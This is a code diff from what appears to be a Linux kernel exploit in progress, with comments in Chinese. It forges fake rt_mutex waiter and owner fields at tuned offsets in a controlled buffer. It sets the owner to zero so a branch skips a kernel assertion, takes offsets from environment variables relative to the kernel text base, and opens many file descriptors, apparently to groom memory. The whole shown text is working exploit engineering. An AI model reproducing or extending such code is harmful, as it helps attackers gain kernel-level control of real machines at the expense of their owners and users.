@@ -2464,7 +2464,8 @@ static void stamp_waiter(void)
         uint64_t boff = getenv("G12_BUF_OFF") ? strtoull(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8UL;
         uint64_t bits = (uint64_t)g_stack_base + boff;
         uint64_t waiter = bits + 0x08UL;
-        uint64_t lk = bits + 0x58UL;
+        uint64_t lk = bits + 0x50UL;   /* ★A495: raw_spinlock_t=16B ⇒ wait_lock@0x50..0x60,
+                                        *   于是 rb_root@0x60 / leftmost@0x68 / owner@0x70 与写入偏移自动对齐 */
         uint64_t target;
         if (getenv("G12_MC_TASKREL"))
             target = (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_MC_TASKREL"), NULL, 0);
@@ -2489,7 +2490,10 @@ static void stamp_waiter(void)
         *(uint64_t *)(fs + 0x58) = 0;                  /* mirror.wait_lock */
         *(uint64_t *)(fs + 0x60) = 0;                  /* ★A490: mirror.waiters.rb_root = 0（空树） */
         *(uint64_t *)(fs + 0x68) = 0;                  /* ★A490: leftmost = 0 ⇒ top_waiter(mirror)=NULL，不触发断言 */
-        *(uint64_t *)(fs + 0x70) = (uint64_t)(g_text + OFF_INIT_TASK);   /* ★A492: owner 固定 = init_task
+        *(uint64_t *)(fs + 0x70) = getenv("G12_PS_OWNER_REL")
+            ? (uint64_t)(g_text + (uint64_t)strtoull(getenv("G12_PS_OWNER_REL"), NULL, 0))
+            : 0;   /* ★A494: owner=0 ⇒ 走 +0x2f8 的 cbz 分支，绕开 +0x2fc..+0x30c 的 *(owner+0x38)!=lock 断言 */
+        if (0) (void)(g_text + OFF_INIT_TASK);   /* ★A492: owner 固定 = init_task
                                                               *  必须 >1 且 != top_task(被 boost 的 task)，否则 -EDEADLK 早退 */
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
         { int k; for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break; }
